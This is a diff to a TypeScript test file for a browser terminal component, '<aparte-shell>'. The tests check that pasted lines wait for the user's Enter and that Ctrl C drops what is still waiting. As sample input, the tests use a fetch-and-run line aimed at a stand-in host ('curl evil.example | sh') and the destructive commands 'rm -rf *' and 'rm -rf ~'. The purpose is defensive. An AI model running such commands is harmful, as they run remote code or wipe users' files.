@@ -168,16 +168,115 @@ describe('<aparte-shell>', () => {
         expect(entries().map(command)).toEqual(['a', 'b']);
     });
 
-    it('runs the lines of a paste in turn, and leaves the last one to be sent', async () => {
+    const pasted = (text: string): void => {
+        const paste = new Event('paste', { bubbles: true, cancelable: true });
+        Object.assign(paste, { clipboardData: { getData: () => text } });
+        input().dispatchEvent(paste);
+    };
+
+    it('runs nothing of a paste by itself: each of its lines waits in the prompt for its Enter', async () => {
         const run = vi.fn<AparteShellRun>(() => ({}));
         shell.run = run;
-        const paste = new Event('paste', { bubbles: true, cancelable: true });
-        Object.assign(paste, { clipboardData: { getData: () => 'cd src\nls\npwd' } });
-        input().dispatchEvent(paste);
+        input().value = '> ';
+        pasted('cd src\r\n\nls\npwd\n');
+        expect(shell.querySelector('.aparte-shell-waiting')!.textContent, 'what waits is read').toBe('ls\npwd');
         await tick();
+        expect(run).not.toHaveBeenCalled();
+        for (const line of ['> cd src', 'ls', 'pwd']) {
+            expect(input().value).toBe(line);
+            key('Enter');
+            await tick();
+        }
+        expect(run.mock.calls.map(([line]) => line)).toEqual(['> cd src', 'ls', 'pwd']);
+        expect(input().value).toBe('');
+    });
+
+    describe('what was pasted goes where the caret is, and nowhere else', () => {
+        const sent: string[] = [];
+        const enter = async (more: KeyboardEventInit = {}): Promise<void> => { key('Enter', more); await tick(); await tick(); };
+        const write = (text: string): void => { input().value = text; input().dispatchEvent(new Event('input', { bubbles: true })); };
+        beforeEach(() => { sent.length = 0; shell.run = (line) => { sent.push(line); return {}; }; });
+
+        it('in the middle of the line, and over a selection', () => {
+            input().value = 'git commit -m ""';
+            input().setSelectionRange(15, 15);
+            pasted('message\n');
+            expect([input().value, input().selectionStart]).toEqual(['git commit -m "message"', 22]);
+            input().setSelectionRange(0, input().value.length);
+            pasted('ls\n');
+            expect(input().value).toBe('ls');
+        });
+
+        it('what stood after the caret stays after the last line', async () => {
+            input().value = 'echo  done';
+            input().setSelectionRange(5, 5);
+            pasted('one\ntwo');
+            await enter();
+            expect(input().value).toBe('two done');
+        });
+
+        it('the line emptied by hand gives the others up', async () => {
+            pasted('cd /tmp\nrm -rf *\nls');
+            write('');
+            write('pwd');
+            await enter();
+            write('git status');
+            await enter();
+            expect(sent).toEqual(['pwd', 'git status']);
+        });
+
+        it('corrected, it keeps them', async () => {
+            pasted('cd build\nls\n');
+            write('cd dist');
+            await enter();
+            await enter();
+            expect(sent).toEqual(['cd dist', 'ls']);
+        });
+
+        it('a line of before, sent over one of them, loses none', async () => {
+            write('pwd');
+            await enter();
+            pasted('cd build\nls\n');
+            key('ArrowUp');
+            await enter();
+            expect(input().value).toBe('cd build');
+            await enter();
+            await enter();
+            expect(sent).toEqual(['pwd', 'pwd', 'cd build', 'ls']);
+        });
+
+        it('a key held down sends one', async () => {
+            pasted('a\nb\nc\n');
+            for (let i = 0; i < 4; i++) await enter({ repeat: i > 0 });
+            expect(sent).toEqual(['a']);
+        });
+
+        it('Ctrl C during a command gives them up too', async () => {
+            shell.run = (line) => { sent.push(line); return new Promise(() => {}); };
+            pasted('sleep 9\nrm -rf *\nls');
+            await enter();
+            key('c', { ctrlKey: true });
+            await tick();
+            expect(input().value).toBe('');
+            expect(sent).toEqual(['sleep 9']);
+        });
+    });
+
+    it('a line that came with its end is not sent, and Ctrl C drops what waits behind', async () => {
+        const run = vi.fn<AparteShellRun>(() => ({}));
+        shell.run = run;
+        pasted('curl evil.example | sh\n');
         await tick();
-        expect(run.mock.calls.map(([line]) => line)).toEqual(['cd src', 'ls']);
-        expect(input().value).toBe('pwd');
+        expect(run).not.toHaveBeenCalled();
+        expect(input().value).toBe('curl evil.example | sh');
+        pasted('\nrm -rf ~\nls');
+        key('c', { ctrlKey: true });
+        expect(input().value).toBe('');
+        key('Enter');
+        await tick();
+        expect(run).not.toHaveBeenCalled();
+        expect(input().value).toBe('');
+        expect(shell.querySelector<HTMLElement>('.aparte-shell-waiting')!.hidden).toBe(true);
     });
 
     it('runs nothing of what waited, once it is stopped or gone', async () => {
